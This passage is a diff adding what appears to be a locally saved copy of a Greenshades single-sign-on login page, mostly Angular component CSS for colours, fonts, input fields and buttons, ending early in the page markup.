+            src="../Greenshades/js/recaptcha__ru.js.Без названия"
+            crossorigin="anonymous"
+            integrity="sha384-wVWzajdXM7rKXSppDHleO+xqaXIuiUcGlPeXm6yOedW0RZHsv+DjGT8y5T13fuNP"
+        ></script>
+        <script _ngcontent-wgh-c85="" type="text/javascript" src="../Greenshades/js/api.js.Без названия"></script>
+        <style>
+            [_ngcontent-wgh-c62]:root {
+                --font-color: #333333;
+                --background-even-color: #f2f2f2;
+                --background-odd-color: white;
+                --border-color: #c0c0c0;
+                --selected-color: #d3d3d3;
+                --blue: #0073c6;
+                --lightblue: #2e6da4;
+                --darkblue: #00278e;
+                --green: #00783e;
+                --darkgreen: #006c37;
+                --lightgray: #fafafa;
+                --gray: #f2f2f2;
+                --darkgray: #d3d3d3;
+                --darkestgray: #bcbcbc;
+                --dark: #353536;
+                --darkest: #000000;
+                --lightblack: #707070;
+                --red: #a94442;
+                --yellow: #ebc034;
+                --primary-blue: #216df1;
+                --primary-dark-blue: #062a47;
+                --primary-blue-2: #103473;
+                --primary-blue-3: #1951b3;
+                --primary-purple: #3a0ca3;
+                --primary-light-green: #85c441;
+                --primary-green: #0a8944;
+                --primary-dark-green: #214622;
+                --secondary-brand: #0d9389;
+                --secondary-sand: #ede6dd;
+                --secondary-pale-green: #cbe3aa;
+                --secondary-light-blue: #edf4ff;
+                --neutral-black: #000000;
+                --neutral-gray-1: #353536;
+                --neutral-gray-2: #747575;
+                --neutral-gray-3: #e9ebed;
+                --neutral-gray-4: #f9f9f9;
+                --neutral-gray-5: #d9d9d9;
+                --neutral-background: #f3f4f5;
+                --neutral-white: #ffffff;
+                --warning: #f5d50c;
+                --error: #b10625;
+                --error-2: #700317;
+                --error-3: #96051f;
+                --information: #3a0ca3;
+                --in-progress: #ed7c2e;
+                --successful: #116700;
+                --default-font: Source Sans Pro, sans-serif;
+                --default-font-bold: Source Sans Pro Bold, sans-serif;
+                --default-font-semibold: Source Sans Pro SemiBold, sans-serif;
+                --pt-serif-font: PT Serif, serif;
+                --pt-serif-font-bold: PT Serif Bold, serif;
+                --pt-serif-font-semibold: PT Serif SemiBold, serif;
+                --pt-serif-font-italic: PT Serif Italic, serif;
+                --card-shadow-2: 0px 2px 6px 0px #00000066;
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-blue[_ngcontent-wgh-c62] {
+                color: var(--primary-blue);
+            }
+            [_ngcontent-wgh-c62]:root .gs-blue[_ngcontent-wgh-c62] {
+                background-color: var(--primary-blue);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-dark-blue[_ngcontent-wgh-c62] {
+                color: var(--primary-dark-blue);
+            }
+            [_ngcontent-wgh-c62]:root .gs-dark-blue[_ngcontent-wgh-c62] {
+                background-color: var(--primary-dark-blue);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-blue-2[_ngcontent-wgh-c62] {
+                color: var(--primary-blue-2);
+            }
+            [_ngcontent-wgh-c62]:root .gs-blue-2[_ngcontent-wgh-c62] {
+                background-color: var(--primary-blue-2);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-blue-3[_ngcontent-wgh-c62] {
+                color: var(--primary-blue-3);
+            }
+            [_ngcontent-wgh-c62]:root .gs-blue-3[_ngcontent-wgh-c62] {
+                background-color: var(--primary-blue-3);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-purple[_ngcontent-wgh-c62] {
+                color: var(--primary-purple);
+            }
+            [_ngcontent-wgh-c62]:root .gs-purple[_ngcontent-wgh-c62] {
+                background-color: var(--primary-purple);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-light-green[_ngcontent-wgh-c62] {
+                color: var(--primary-light-green);
+            }
+            [_ngcontent-wgh-c62]:root .gs-light-green[_ngcontent-wgh-c62] {
+                background-color: var(--primary-light-green);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-green[_ngcontent-wgh-c62] {
+                color: var(--primary-green);
+            }
+            [_ngcontent-wgh-c62]:root .gs-green[_ngcontent-wgh-c62] {
+                background-color: var(--primary-green);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-dark-green[_ngcontent-wgh-c62] {
+                color: var(--primary-dark-green);
+            }
+            [_ngcontent-wgh-c62]:root .gs-dark-green[_ngcontent-wgh-c62] {
+                background-color: var(--primary-dark-green);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-brand[_ngcontent-wgh-c62] {
+                color: var(--secondary-brand);
+            }
+            [_ngcontent-wgh-c62]:root .gs-brand[_ngcontent-wgh-c62] {
+                background-color: var(--secondary-brand);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-sand[_ngcontent-wgh-c62] {
+                color: var(--secondary-sand);
+            }
+            [_ngcontent-wgh-c62]:root .gs-sand[_ngcontent-wgh-c62] {
+                background-color: var(--secondary-sand);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-pale-green[_ngcontent-wgh-c62] {
+                color: var(--secondary-pale-green);
+            }
+            [_ngcontent-wgh-c62]:root .gs-pale-green[_ngcontent-wgh-c62] {
+                background-color: var(--secondary-pale-green);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-light-blue[_ngcontent-wgh-c62] {
+                color: var(--secondary-light-blue);
+            }
+            [_ngcontent-wgh-c62]:root .gs-light-blue[_ngcontent-wgh-c62] {
+                background-color: var(--secondary-light-blue);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-black[_ngcontent-wgh-c62] {
+                color: var(--neutral-black);
+            }
+            [_ngcontent-wgh-c62]:root .gs-black[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-black);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-gray-1[_ngcontent-wgh-c62] {
+                color: var(--neutral-gray-1);
+            }
+            [_ngcontent-wgh-c62]:root .gs-gray-1[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-gray-1);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-gray-2[_ngcontent-wgh-c62] {
+                color: var(--neutral-gray-2);
+            }
+            [_ngcontent-wgh-c62]:root .gs-gray-2[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-gray-2);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-gray-3[_ngcontent-wgh-c62] {
+                color: var(--neutral-gray-3);
+            }
+            [_ngcontent-wgh-c62]:root .gs-gray-3[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-gray-3);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-gray-4[_ngcontent-wgh-c62] {
+                color: var(--neutral-gray-4);
+            }
+            [_ngcontent-wgh-c62]:root .gs-gray-4[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-gray-4);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-gray-5[_ngcontent-wgh-c62] {
+                color: var(--neutral-gray-5);
+            }
+            [_ngcontent-wgh-c62]:root .gs-gray-5[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-gray-5);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-background[_ngcontent-wgh-c62] {
+                color: var(--neutral-background);
+            }
+            [_ngcontent-wgh-c62]:root .gs-background[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-background);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-white[_ngcontent-wgh-c62] {
+                color: var(--neutral-white);
+            }
+            [_ngcontent-wgh-c62]:root .gs-white[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-white);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-warning[_ngcontent-wgh-c62] {
+                color: var(--warning);
+            }
+            [_ngcontent-wgh-c62]:root .gs-warning[_ngcontent-wgh-c62] {
+                background-color: var(--warning);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-error[_ngcontent-wgh-c62] {
+                color: var(--error);
+            }
+            [_ngcontent-wgh-c62]:root .gs-error[_ngcontent-wgh-c62] {
+                background-color: var(--error);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-error-2[_ngcontent-wgh-c62] {
+                color: var(--error-2);
+            }
+            [_ngcontent-wgh-c62]:root .gs-error-2[_ngcontent-wgh-c62] {
+                background-color: var(--error-2);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-error-3[_ngcontent-wgh-c62] {
+                color: var(--error-3);
+            }
+            [_ngcontent-wgh-c62]:root .gs-error-3[_ngcontent-wgh-c62] {
+                background-color: var(--error-3);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-information[_ngcontent-wgh-c62] {
+                color: var(--information);
+            }
+            [_ngcontent-wgh-c62]:root .gs-information[_ngcontent-wgh-c62] {
+                background-color: var(--information);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-in-progress[_ngcontent-wgh-c62] {
+                color: var(--in-progress);
+            }
+            [_ngcontent-wgh-c62]:root .gs-in-progress[_ngcontent-wgh-c62] {
+                background-color: var(--in-progress);
+            }
+            [_ngcontent-wgh-c62]:root .gs-text-successful[_ngcontent-wgh-c62] {
+                color: var(--successful);
+            }
+            [_ngcontent-wgh-c62]:root .gs-successful[_ngcontent-wgh-c62] {
+                background-color: var(--successful);
+            }
+            .gs-title[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro"
+                font-size: 32px;
+                font-weight: bold;
+                line-height: 31px;
+                color: var(--dark);
+            }
+            .gs-header-1[_ngcontent-wgh-c62] {
+                font-family: "PT Serif", serif;
+                font-size: 32px;
+                font-weight: bold;
+                line-height: 42px;
+                color: var(--dark);
+            }
+            .gs-header-2[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 24px;
+                font-weight: bold;
+                line-height: 31px;
+                color: var(--dark);
+            }
+            .gs-header-3[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 20px;
+                line-height: 26px;
+                color: var(--darkest);
+            }
+            .gs-header-bold-3[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 20px;
+                font-weight: 600;
+                line-height: 26px;
+                color: var(--darkest);
+            }
+            .gs-header-4[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 18px;
+                line-height: 26px;
+                color: var(--darkest);
+            }
+            .gs-header-bold-4[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 18px;
+                font-weight: 600;
+                line-height: 26px;
+                color: var(--darkest);
+            }
+            .gs-body[_ngcontent-wgh-c62],
+            [_nghost-wgh-c62] input[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-bold[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                font-weight: 700;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-semi-bold[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                font-weight: 600;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-italic[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                font-style: italic;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-light-italic[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                font-weight: 300;
+                font-style: italic;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-underline[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                text-decoration: underline;
+                font-size: 16px;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-small[_ngcontent-wgh-c62],
+            [_nghost-wgh-c62] .compact-input[_ngcontent-wgh-c62] input[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 14px;
+                line-height: 18px;
+                font-weight: 400;
+                color: var(--darkest);
+            }
+            .gs-small-bold[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 14px;
+                font-weight: 700;
+                line-height: 18px;
+                color: var(--darkest);
+            }
+            .gs-small-semi-bold[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 14px;
+                font-weight: 600;
+                line-height: 18px;
+                color: var(--darkest);
+            }
+            .gs-small-underline[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                text-decoration: underline;
+                font-size: 14px;
+                line-height: 18px;
+                color: var(--darkest);
+            }
+            .gs-xsmall[_ngcontent-wgh-c62] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 12px;
+                line-height: 16px;
+                color: var(--darkest);
+            }
+            [_nghost-wgh-c62] {
+                display: flex;
+                flex-direction: column;
+                width: 100%;
+                position: relative;
+                text-align: left;
+            }
+            @media (max-width: 767px) {
+                [_nghost-wgh-c62] {
+                    width: 100%;
+                }
+            }
+            .ng-touched.ng-invalid[_nghost-wgh-c62] .input-container[_ngcontent-wgh-c62] {
+                border: thin solid var(--error);
+            }
+            .ng-touched.ng-invalid[_nghost-wgh-c62] .gs-text-helper[_ngcontent-wgh-c62] {
+                color: var(--error);
+            }
+            [_nghost-wgh-c62] .input-container[_ngcontent-wgh-c62] .success-glyph[_ngcontent-wgh-c62] {
+                display: none;
+            }
+            [_nghost-wgh-c62] .input-container.successful[_ngcontent-wgh-c62] {
+                border: thin solid var(--primary-green);
+            }
+            [_nghost-wgh-c62] .input-container.successful[_ngcontent-wgh-c62] .success-glyph[_ngcontent-wgh-c62] {
+                display: flex;
+            }
+            [_nghost-wgh-c62] input[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-white);
+            }
+            [_nghost-wgh-c62] input.password[_ngcontent-wgh-c62] {
+                text-security: disc;
+                -webkit-text-security: disc;
+                -moz-text-security: disc;
+                min-height: 32px;
+            }
+            @supports (-moz-appearance: none) {
+                [_nghost-wgh-c62] input.password[_ngcontent-wgh-c62] {
+                    font-family: "text-security-disc";
+                }
+            }
+            [_nghost-wgh-c62] input.password[_ngcontent-wgh-c62]::placeholder {
+                font-family: "Source Sans Pro", sans-serif;
+            }
+            [disabled="false"][_nghost-wgh-c62] input[_ngcontent-wgh-c62]:-webkit-autofill,
+            [disabled="false"][_nghost-wgh-c62] input[_ngcontent-wgh-c62]:-webkit-autofill:hover,
+            [disabled="false"][_nghost-wgh-c62] input[_ngcontent-wgh-c62]:-webkit-autofill:focus,
+            [disabled="false"][_nghost-wgh-c62] input[_ngcontent-wgh-c62]:-webkit-autofill:active,
+            [disabled="false"][_nghost-wgh-c62] input[_ngcontent-wgh-c62]:-internal-autofill-selected,
+            [disabled="false"][_nghost-wgh-c62] input[_ngcontent-wgh-c62]:-internal-autofill-selected:hover,
+            [disabled="false"][_nghost-wgh-c62] input[_ngcontent-wgh-c62]:-internal-autofill-selected:focus,
+            [disabled="false"][_nghost-wgh-c62] input[_ngcontent-wgh-c62]:-internal-autofill-selected:active {
+                background-color: var(--neutral-white);
+                -webkit-box-shadow: 0 0 0 50px white inset;
+            }
+            [_nghost-wgh-c62] input[_ngcontent-wgh-c62] {
+                height: 100%;
+                border: none;
+                box-sizing: border-box;
+                padding: 8px;
+                outline: none;
+                margin: 1px 0;
+                transition: none !important;
+            }
+            [_nghost-wgh-c62] input[_ngcontent-wgh-c62]::-webkit-input-placeholder {
+                color: var(--neutral-gray-2);
+            }
+            [_nghost-wgh-c62] .fa-eye[_ngcontent-wgh-c62],
+            [_nghost-wgh-c62] .fa-eye-slash[_ngcontent-wgh-c62] {
+                display: block;
+            }
+            [_nghost-wgh-c62] .fa-check-circle[_ngcontent-wgh-c62] {
+                color: #04672e;
+            }
+            [_nghost-wgh-c62] .input-container[_ngcontent-wgh-c62] {
+                display: flex;
+                background-color: var(--neutral-white);
+                flex-direction: row;
+                align-items: center;
+                border: thin solid var(--neutral-gray-2);
+                border-radius: 4px !important;
+                padding: 1px;
+                margin-top: 6px;
+                margin-left: -3px;
+
+            }
+            [_nghost-wgh-c62] .input-container[_ngcontent-wgh-c62]:focus-within {
+                border: thin solid var(--information) !important;
+            }
+            [_nghost-wgh-c62] .input-container[_ngcontent-wgh-c62] input[_ngcontent-wgh-c62] {
+                flex: 1;
+                width: 100%;
+                height: 100%;
+            }
+            [disabled="true"][_nghost-wgh-c62] .input-container[_ngcontent-wgh-c62] {
+                background-color: var(--neutral-background);
+            }
+            [disabled="true"][_nghost-wgh-c62] input[_ngcontent-wgh-c62] {
+                background: var(--neutral-background);
+            }
+            [_nghost-wgh-c62] .glyph-container[_ngcontent-wgh-c62] {
+                margin-right: 5px;
+                margin-left: 5px;
+                display: flex;
+                flex-direction: column;
+                align-items: center;
+                height: 40px;
+                justify-content: center;
+            }
+            [_nghost-wgh-c62] .glyph-container[_ngcontent-wgh-c62] i[_ngcontent-wgh-c62] {
+                margin: 0 auto;
+                font-size: 16px;
+            }
+            [_nghost-wgh-c62] input[_ngcontent-wgh-c62]::-webkit-outer-spin-button,
+            [_nghost-wgh-c62] input[_ngcontent-wgh-c62]::-webkit-inner-spin-button {
+                -webkit-appearance: none;
+                margin: 0;
+            }
+            [_nghost-wgh-c62] input[type="number"][_ngcontent-wgh-c62] {
+                -moz-appearance: textfield;
+            }
+            [_nghost-wgh-c62] .number-picker.glyph-container[_ngcontent-wgh-c62] {
+                margin-right: 8px;
+                margin-left: 8px;
+            }
+            [_nghost-wgh-c62] .number-picker[_ngcontent-wgh-c62] .caret-up[_ngcontent-wgh-c62],
+            [_nghost-wgh-c62] .number-picker[_ngcontent-wgh-c62] .caret-down[_ngcontent-wgh-c62] {
+                height: 100%;
+                display: flex;
+                cursor: pointer;
+                position: relative;
+            }
+            [_nghost-wgh-c62]
+                .number-picker[_ngcontent-wgh-c62]
+                .caret-up[_ngcontent-wgh-c62]
+                .caret-click[_ngcontent-wgh-c62],
+            [_nghost-wgh-c62]
+                .number-picker[_ngcontent-wgh-c62]
+                .caret-down[_ngcontent-wgh-c62]
+                .caret-click[_ngcontent-wgh-c62] {
+                position: absolute;
+                top: 0;
+                bottom: 0;
+                left: 0;
+                right: 0;
+                z-index: 2;
+            }
+            [_nghost-wgh-c62] .number-picker[_ngcontent-wgh-c62] .caret-up[_ngcontent-wgh-c62] {
+                align-items: flex-end;
+            }
+            [_nghost-wgh-c62]
+                .number-picker[_ngcontent-wgh-c62]
+                .caret-up[_ngcontent-wgh-c62]
+                i[_ngcontent-wgh-c62]:before {
+                position: relative;
+                bottom: -4px;
+            }
+            [_nghost-wgh-c62] .number-picker[_ngcontent-wgh-c62] .caret-down[_ngcontent-wgh-c62] {
+                align-items: flex-start;
+            }
+            [_nghost-wgh-c62]
+                .number-picker[_ngcontent-wgh-c62]
+                .caret-down[_ngcontent-wgh-c62]
+                i[_ngcontent-wgh-c62]:before {
+                position: relative;
+                top: -4px;
+            }
+            [_nghost-wgh-c62] .number-picker[_ngcontent-wgh-c62] i[_ngcontent-wgh-c62] {
+                font-size: 14px !important;
+                z-index: 1;
+            }
+            [_nghost-wgh-c62] .hide[_ngcontent-wgh-c62] {
+                display: none;
+            }
+            [_nghost-wgh-c62] .compact-input[_ngcontent-wgh-c62] {
+                min-height: 24px;
+                height: 24px;
+            }
+            [_nghost-wgh-c62] .compact-input[_ngcontent-wgh-c62] input.password[_ngcontent-wgh-c62] {
+                min-height: 20px;
+                height: 20px;
+            }
+        </style>
+        <style>
+            .gs-title[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 32px;
+                font-weight: bold;
+                line-height: 31px;
+                color: var(--dark);
+            }
+            .gs-header-1[_ngcontent-wgh-c72] {
+                font-family: "PT Serif", serif;
+                font-size: 32px;
+                font-weight: bold;
+                line-height: 42px;
+                color: var(--dark);
+            }
+            .gs-header-2[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 24px;
+                font-weight: bold;
+                line-height: 31px;
+                color: var(--dark);
+            }
+            .gs-header-3[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 20px;
+                line-height: 26px;
+                color: var(--darkest);
+            }
+            .gs-header-bold-3[_ngcontent-wgh-c72],
+            .gsr-button__full[_nghost-wgh-c72],
+            .gsr-button__large[_nghost-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 20px;
+                font-weight: 600;
+                line-height: 26px;
+                color: var(--darkest);
+            }
+            .gs-header-4[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 18px;
+                line-height: 26px;
+                color: var(--darkest);
+            }
+            .gs-header-bold-4[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 18px;
+                font-weight: 600;
+                line-height: 26px;
+                color: var(--darkest);
+            }
+            .gs-body[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-bold[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                font-weight: 700;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-semi-bold[_ngcontent-wgh-c72],
+            .gsr-button__small[_nghost-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                font-weight: 600;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-italic[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                font-style: italic;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-light-italic[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 16px;
+                font-weight: 300;
+                font-style: italic;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-body-underline[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                text-decoration: underline;
+                font-size: 16px;
+                line-height: 21px;
+                color: var(--darkest);
+            }
+            .gs-small[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 14px;
+                line-height: 18px;
+                font-weight: 400;
+                color: var(--darkest);
+            }
+            .gs-small-bold[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 14px;
+                font-weight: 700;
+                line-height: 18px;
+                color: var(--darkest);
+            }
+            .gs-small-semi-bold[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 14px;
+                font-weight: 600;
+                line-height: 18px;
+                color: var(--darkest);
+            }
+            .gs-small-underline[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                text-decoration: underline;
+                font-size: 14px;
+                line-height: 18px;
+                color: var(--darkest);
+            }
+            .gs-xsmall[_ngcontent-wgh-c72] {
+                font-family: "Source Sans Pro", sans-serif;
+                font-size: 12px;
+                line-height: 16px;
+                color: var(--darkest);
+            }
+            [_nghost-wgh-c72] {
+                display: flex;
+                justify-content: center;
+                align-items: center;
+                overflow: hidden;
+                min-width: 40px;
+                min-height: 40px;
+                width: -moz-fit-content;
+                width: fit-content;
+                width: -moz-max-content;
+                -webkit-user-select: none;
+                user-select: none;
+                text-wrap: nowrap;
+            }
+            [_nghost-wgh-c72]:not(:has(.gsr-btn-icon)) {
+                min-width: 100px;
+            }
+            [class*="gsr-button__"][_nghost-wgh-c72] {
+                transition: all 0.3s ease-out;
+            }
+            .icon-only[_nghost-wgh-c72] {
+                padding: 12px 8px !important;
+            }
+            [_nghost-wgh-c72]:not(.large):not(.full) .gsr-btn-icon[_ngcontent-wgh-c72] {
+                font-size: 16px;
+            }
+            [_nghost-wgh-c72] .gsr-btn-icon[_ngcontent-wgh-c72] {
+                font-weight: 400 !important;
+            }
+            [_nghost-wgh-c72] .gsr-btn-icon[_ngcontent-wgh-c72]:first-child {
+                margin-right: 4px;
+            }
+            [_nghost-wgh-c72] .gsr-btn-icon[_ngcontent-wgh-c72]:last-child {
+                margin-left: 4px;
+            }
+            [_nghost-wgh-c72]:hover {
+                cursor: pointer;
+            }
+            .disabled[_nghost-wgh-c72] {
+                background: var(--neutral-gray-3) !important;
+                border: 1px solid var(--neutral-gray-2) !important;
+                box-sizing: border-box;
+                border-radius: 8px;
+                color: var(--neutral-gray-2) !important;
+                cursor: default !important;
+            }
+            .disabled[_nghost-wgh-c72]:active {
+                cursor: default !important;
+                border: none;
+                box-shadow: none !important;
+            }
+            .gsr-button__small[_nghost-wgh-c72] {
+                padding: 10px 12px !important;
+                height: 40px;
+                max-height: 40px;
+                border-radius: 5px !important;
+            }
+            .gsr-button__large[_nghost-wgh-c72] {
+                padding: 14px 24px;
+                min-height: 56px;
+                width: 268px;
+            }
+            @media (max-width: 767px) {
+                .gsr-button__large[_nghost-wgh-c72] {
+                    width: 100%;
+                }
+            }
+            .gsr-button__full[_nghost-wgh-c72] {
+                padding: 14px 24px;
+                width: 100%;
+                min-height: 56px;
+            }
+            .gsr-button__primary[_nghost-wgh-c72] {
+                background: var(--primary-blue);
+                border: 1px solid var(--primary-blue);
+                box-sizing: border-box;
+                border-radius: 8px;
+                color: var(--neutral-white);
+            }
+            @media (hover: hover) {
+                .gsr-button__primary[_nghost-wgh-c72]:hover {
+                    background: #0546b6;
+                    border-color: #0546b6;
+                }
+            }
+            .gsr-button__primary[_nghost-wgh-c72]:active,
+            .gsr-button__primary.active[_nghost-wgh-c72] {
+                background: #083d98;
+                border: 1px solid #0c234b;
+                box-shadow: 0 1px 7px 3px #0c234b inset;
+            }
+            .gsr-button__secondary[_nghost-wgh-c72]:not(.disabled) {
+                background: var(--neutral-white);
+                border: 1px solid var(--primary-blue);
+                box-sizing: border-box;
+                border-radius: 8px;
+                color: var(--primary-blue);
+            }
+            @media (hover: hover) {
+                .gsr-button__secondary[_nghost-wgh-c72]:not(.disabled):hover {
+                    background: var(--primary-blue);
+                    border-color: var(--primary-blue);
+                    color: var(--neutral-white);
+                }
+            }
+            .gsr-button__secondary[_nghost-wgh-c72]:not(.disabled):active {
+                background: #083d98;
+                border: 1px solid #0c234b;
+                box-shadow: 0 1px 7px 3px #0c234b inset;
+            }
+            .gsr-button__ghost[_nghost-wgh-c72] {
+                color: var(--neutral-black);
+            }
+            @media (hover: hover) {
+                .gsr-button__ghost[_nghost-wgh-c72]:hover {
+                    -webkit-text-decoration-line: underline;
+                    text-decoration-line: underline;
+                }
+            }
+            .gsr-button__ghost[_nghost-wgh-c72]:active {
+                -webkit-text-decoration-line: underline;
+                text-decoration-line: underline;
+                color: var(--neutral-gray-2);
+            }
+            .gsr-button__destructive[_nghost-wgh-c72] {
+                background: var(--error);
+                border: 1px solid var(--error);
+                box-sizing: border-box;
+                border-radius: 8px;
+                color: var(--neutral-white);
+            }
+            @media (hover: hover) {
+                .gsr-button__destructive[_nghost-wgh-c72]:hover {
+                    background: #8d061f;
+                    border-color: #8d061f;
+                }
+            }
+            .gsr-button__destructive[_nghost-wgh-c72]:active {
+                background: #560313;
+                border-color: #3e0711;
+                box-shadow: 0 1px 7px 3px #3e0711 inset;
+            }
+            .gsr-button__dest-secondary[_nghost-wgh-c72] {
+                background: var(--neutral-white);
+                border: 1px solid var(--error);
+                box-sizing: border-box;
+                border-radius: 8px;
+                color: var(--error);
+            }
+            @media (hover: hover) {
+                .gsr-button__dest-secondary[_nghost-wgh-c72]:hover {
+                    background: var(--error);
+                    border-color: var(--error);
+                    color: var(--neutral-white);
+                }
+            }
+            .gsr-button__dest-secondary[_nghost-wgh-c72]:active {
+                background: var(--error-3);
+                border-color: var(--error-3);
+                color: var(--neutral-white);
+            }
+            [_nghost-wgh-c72] button[_ngcontent-wgh-c72] {
+                background: none;
+                border: none;
+                cursor: inherit;
+            }
+        </style>
+        <style>
+            [_nghost-wgh-c73] {
+                background: #ffffff;
+                box-shadow: 0 3px 6px -1px #0006;
+                border-radius: 5px;
+                padding: 16px;
+                min-height: 56px;
+                display: block;
+            }
+            .in-progress[_nghost-wgh-c73],
+            .error[_nghost-wgh-c73],
+            .information[_nghost-wgh-c73],
+            .secondary-brand[_nghost-wgh-c73] {
+                border-top: 8.5px solid;
+                padding-top: 7.5px;
+                border-color: var(--in-progress);
+            }
+            .secondary-brand[_nghost-wgh-c73] {
+                border-color: var(--secondary-brand);
+            }
+            .error[_nghost-wgh-c73] {
+                border-color: var(--error);
+            }
+            .information[_nghost-wgh-c73] {
+                border-color: var(--information);
+            }
+            .disabled[_nghost-wgh-c73] {
+                background: var(--neutral-gray-3);
+            }
+        </style>
+    </head>
+    <style>
+    @font-face {
+        font-family: 'PT Serif PRO';
+        src: url('PTSerifPro.woff2') format('woff2');
+    }
+    </style>
+    <style>
+    @font-face {
+        font-family: 'Source Sans Pro';
+        src: url('SourceSansPro-Regular.woff2') format('woff2');
+    }
+
+</style>
+
+
+    <body>
+        <app-root ng-version="12.2.17">
+            <div>
+                <router-outlet></router-outlet>
+                <sso-home _nghost-wgh-c93="">
+                    <sso-shell _ngcontent-wgh-c93="" _nghost-wgh-c85="">
+                        <div _ngcontent-wgh-c85="" id="outer-container">
+                            <!----><!---->
+                            <div _ngcontent-wgh-c85="" class="gs-container top-screen">
+                                <div _ngcontent-wgh-c85="" class="gs-row">
+                                    <div
+                                        _ngcontent-wgh-c85=""
+                                        gscol="sm-4 md-8 lg-6 xg-6"
+                                        class="gs-col gs-span-sm-4 gs-span-md-8 gs-span-lg-6 gs-span-xg-6"
+                                    >
+                                        <div _ngcontent-wgh-c85="" id="side-bar-container-2">
+                                            <div _ngcontent-wgh-c85="" class="company-box">
+                                                <div _ngcontent-wgh-c85="" class="cta">
+                                                    <!----><span
+                                                        _ngcontent-wgh-c85=""
+                                                        style="
